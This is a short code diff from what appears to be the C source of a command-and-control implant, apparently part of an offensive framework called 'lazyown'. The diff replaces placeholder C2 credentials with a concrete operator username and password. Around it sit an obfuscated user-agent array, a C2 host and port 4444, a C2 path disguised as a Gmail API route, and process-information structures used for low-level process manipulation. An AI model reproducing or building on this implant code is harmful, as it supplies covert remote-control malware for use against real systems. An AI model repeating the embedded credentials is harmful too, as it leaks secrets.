@@ -254,8 +254,8 @@ unsigned char OBF_USER_AGENT[] = { 126,92,73,90,95,95,82,28,6,29,3,19,27,100,90,
 #define MAX_RETRIES 3
 #define C2_HOST "192.168.122.1"
 #define LC2_HOST L"192.168.122.1"
-#define C2_USER "CHANGE_ME_C2_USER"
-#define C2_PASS "CHANGE_ME_C2_PASS"
+#define C2_USER "operator_jq81whcp"
+#define C2_PASS "i*SdX)HN@lTfY+sNCEe1"
 #define C2_PORT 4444
 #define CONFIG_PATH L"/config.json"
 #define C2_PATH "/gmail/v1/users/lazyown_auto"
@@ -336,7 +336,13 @@ static void init_client_id(void) {
 #define ProcessBasicInformation 0
 #endif
 
-#define CHECK_ERROR(cond, msg)     do {         if (!(cond)) {             printf("[-] %s: %lu\n", msg, GetLastError());             return FALSE;         }     } while(0)
+#define CHECK_ERROR(cond, msg) \
+    do { \
+        if (!(cond)) { \
+            printf("[-] %s: %lu\n", msg, GetLastError()); \
+            return FALSE; \
+        } \
+    } while(0)
 
 
 typedef struct _PROCESS_BASIC_INFORMATION {
